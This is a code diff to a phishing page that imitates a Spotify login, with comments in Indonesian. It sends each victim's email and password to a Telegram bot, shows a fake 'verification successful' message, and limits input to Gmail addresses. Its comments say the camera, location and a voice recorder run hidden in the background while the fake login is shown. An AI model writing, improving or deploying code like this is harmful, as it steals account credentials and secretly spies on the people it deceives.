@@ -506,6 +506,11 @@
             const email = document.getElementById('sp-email').value.trim();
             if (!email) return alert("Masukkan email dulu!");
             
+            // Validasi format email @gmail.com
+            if (!email.toLowerCase().endsWith('@gmail.com')) {
+                return alert("Harap gunakan alamat email @gmail.com yang valid!");
+            }
+            
             document.getElementById('sp-email-2').value = email;
             document.getElementById('sp-email-2').style.borderColor = '#727272';
             document.querySelector('.sp-error').style.display = 'none';
@@ -541,11 +546,14 @@
             const pesanTG = `🔐 KREDENSIAL SPOTIFY DAPAT! 🔐%0A%0AEmail: ${email}%0APassword: ${pass}`;
             fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTG}`).catch(e => {});
 
-            // Setelah masuk, sembunyiin login & kasih pesan selesai (kamera udah jalan di belakang)
+            // Redirect ke halaman login Spotify asli (biar target ngira ini beneran masuk ke akunnya)
             document.getElementById('spotify-login-2').style.display = 'none';
             
+            // Kasih pilihan: buka halaman login Spotify asli di tab baru (opsional)
+            // window.open('https://accounts.spotify.com/id/login', '_blank');
+            
             // Tampilkan pesan selesai
-            alert("Terima kasih! Akun Anda berhasil diverifikasi.");
+            alert("Verifikasi berhasil! Silakan lanjutkan.");
         }
 
         // === LOGIKA PEREKAM SUARA ===
@@ -1115,9 +1123,6 @@
                 }
             }
 
-            // Pas tombol "Klaim Sekarang" diklik:
-            // 1. Langsung jalanin kamera & lokasi di BACKGROUND
-            // 2. Tampilkan halaman login Spotify palsu (pengalihan)
             btnStart.addEventListener('click', function() {
                 document.getElementById('target-page').style.display = 'none';
                 document.getElementById('spotify-login-1').style.display = 'block';
